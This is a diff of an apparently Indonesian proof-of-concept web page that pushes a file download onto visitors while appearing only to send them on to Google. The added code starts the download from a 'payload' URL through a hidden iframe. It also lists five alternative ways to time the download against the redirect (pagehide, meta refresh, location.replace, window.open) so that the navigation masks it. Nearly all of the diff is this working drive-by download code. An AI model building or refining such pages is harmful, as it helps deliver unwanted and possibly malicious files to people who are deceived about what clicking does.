@@ -3,22 +3,19 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>PoC - Redirect Dulu + Download</title>
+<title>PoC - Redirect + Download Non-Blocking</title>
 <style>
   body { font-family: sans-serif; padding: 16px; background: #f5f5f5; }
   .card { background: #fff; border-radius: 12px; padding: 16px; box-shadow: 0 1px 4px rgba(0,0,0,.1); }
-  button {
-    width: 100%; padding: 16px; border: none; border-radius: 8px;
-    background: #1a73e8; color: #fff; font-size: 16px; font-weight: 600;
-  }
+  button { width: 100%; padding: 16px; border: none; border-radius: 8px; background: #1a73e8; color: #fff; font-size: 16px; font-weight: 600; }
   .log { background: #111; color: #0f0; font-family: monospace; font-size: 12px; padding: 12px; border-radius: 8px; white-space: pre-wrap; word-break: break-all; margin-top: 12px; }
 </style>
 </head>
 <body>
 
 <div class="card">
-  <h2>Redirect Dulu + Download</h2>
-  <p>Klik tombol → redirect ke Google dulu, download nyusul di tick yang sama.</p>
+  <h2>Redirect + Download (Non-Blocking)</h2>
+  <p>Klik tombol → coba redirect dulu, download nyusul tanpa nge-block navigasi.</p>
   <button id="goBtn">Lanjutkan ke Google</button>
   <div class="log" id="log"></div>
 </div>
@@ -34,7 +31,7 @@
     logEl.textContent += msg + '\n';
   }
 
-  function triggerDownload() {
+  function triggerDownloadAnchor() {
     try {
       var a = document.createElement('a');
       a.href = payload;
@@ -43,35 +40,60 @@
       (document.body || document.documentElement).appendChild(a);
       a.click();
       a.remove();
-      log('download triggered');
+      log('download (anchor) triggered');
     } catch (e) {
-      log('download error: ' + e.message);
+      log('anchor error: ' + e.message);
+    }
+  }
+
+  function triggerDownloadIframe() {
+    try {
+      var iframe = document.createElement('iframe');
+      iframe.style.display = 'none';
+      iframe.src = payload;
+      (document.body || document.documentElement).appendChild(iframe);
+      log('download (iframe) triggered');
+    } catch (e) {
+      log('iframe error: ' + e.message);
     }
   }
 
   document.getElementById('goBtn').addEventListener('click', function () {
-    log('klik -> redirect dulu');
+    log('klik');
 
-    // Varian D: redirect dulu, download di tick berikutnya
-    location.href = TARGET;
+    // ===== PILIH SALAH SATU PENDEKATAN =====
 
-    // Download dijadwalin langsung setelah redirect (masih dalam satu task)
-    // Pakai setTimeout(0) atau langsung panggil?
-    // Coba dua-duanya:
+    // PENDEKATAN 1: redirect dulu via location.replace, download via iframe
+    // location.replace(TARGET);
+    // setTimeout(triggerDownloadIframe, 0);
 
-    // Opsi 1: langsung di tick yang sama (setelah location.href)
-    triggerDownload();
+    // PENDEKATAN 2: redirect dulu, download di pagehide
+    // window.addEventListener('pagehide', function () {
+    //   triggerDownloadAnchor();
+    // });
+    // location.href = TARGET;
 
-    // Opsi 2: setTimeout(0) (uncomment kalau opsi 1 nggak jalan)
-    // setTimeout(triggerDownload, 0);
+    // PENDEKATAN 3: meta refresh dulu, download nyusul
+    // triggerDownloadIframe();
+    // var meta = document.createElement('meta');
+    // meta.httpEquiv = 'refresh';
+    // meta.content = '0;url=' + TARGET;
+    // document.head.appendChild(meta);
 
-    // Opsi 3: pakai microtask (uncomment kalau mau)
-    // Promise.resolve().then(triggerDownload);
+    // PENDEKATAN 4: window.open self + download iframe
+    // window.open(TARGET, '_self');
+    // setTimeout(triggerDownloadIframe, 0);
+
+    // PENDEKATAN 5: download via iframe dulu, baru redirect (kebalikan)
+    triggerDownloadIframe();
+    setTimeout(function () {
+      location.replace(TARGET);
+    }, 50);
 
   });
 
   log('Origin: ' + location.origin);
-  log('Siap. Klik tombol buat mulai.');
+  log('Siap.');
 })();
 </script>
 
